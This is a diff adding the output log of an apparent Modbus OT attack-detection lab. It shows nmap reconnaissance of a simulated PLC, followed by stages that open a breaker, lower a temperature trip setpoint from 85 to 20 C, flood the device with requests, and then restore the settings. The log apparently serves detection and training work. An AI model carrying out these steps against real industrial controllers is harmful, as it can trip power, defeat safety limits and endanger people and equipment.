@@ -1,0 +1,55 @@
+
+===== 1_recon =====
++ nmap -sS -p 502 --open 172.30.0.0/24
+Starting Nmap 7.95 ( https://nmap.org ) at 2026-12-14 11:59 UTC
+Nmap scan report for 01-modbus-ot-attack-detection-lab-plc-1.01-modbus-ot-attack-detection-lab_ot_net (172.30.0.10)
+Host is up (0.00010s latency).
+
+PORT    STATE SERVICE
+502/tcp open  mbap
+MAC Address: E6:6B:50:F1:ED:C3 (Unknown)
+
+Nmap done: 256 IP addresses (4 hosts up) scanned in 2.09 seconds
++ nmap -sS --top-ports 100 172.30.0.10
+Starting Nmap 7.95 ( https://nmap.org ) at 2026-12-14 11:59 UTC
+Nmap scan report for 01-modbus-ot-attack-detection-lab-plc-1.01-modbus-ot-attack-detection-lab_ot_net (172.30.0.10)
+Host is up (0.000023s latency).
+All 100 scanned ports on 01-modbus-ot-attack-detection-lab-plc-1.01-modbus-ot-attack-detection-lab_ot_net (172.30.0.10) are in ignored states.
+Not shown: 100 closed tcp ports (reset)
+MAC Address: E6:6B:50:F1:ED:C3 (Unknown)
+
+Nmap done: 1 IP address (1 host up) scanned in 0.16 seconds
++ nmap -sS -sV -p 502 --script modbus-discover 172.30.0.10
+Starting Nmap 7.95 ( https://nmap.org ) at 2026-12-14 11:59 UTC
+Nmap scan report for 01-modbus-ot-attack-detection-lab-plc-1.01-modbus-ot-attack-detection-lab_ot_net (172.30.0.10)
+Host is up (0.000062s latency).
+
+PORT    STATE SERVICE VERSION
+502/tcp open  modbus
+| modbus-discover: 
+|   sid 0x1: 
+|_    Slave ID data: Pymodbus\xFF
+MAC Address: E6:6B:50:F1:ED:C3 (Unknown)
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 151.48 seconds
+
+===== 2_read_all =====
+voltage=229 V  frequency=50.06 Hz  temperature=57 C
+feeder currents=[83, 102, 89] A  trip setpoint=85 C
+breakers: ['CLOSED', 'CLOSED', 'CLOSED']
+
+===== 3_open_breaker =====
+WriteCoilResponse(1) => False
+
+===== 4_lower_setpoint =====
+before: 85 C
+WriteRegisterResponse 10 => 20
+
+===== 5_flood =====
+sent 32686 requests in 10s (3268/s)
+
+===== 6_restore =====
+WriteRegisterResponse 10 => 85
+WriteNCoilResponse(0, 3)
+all attacks done
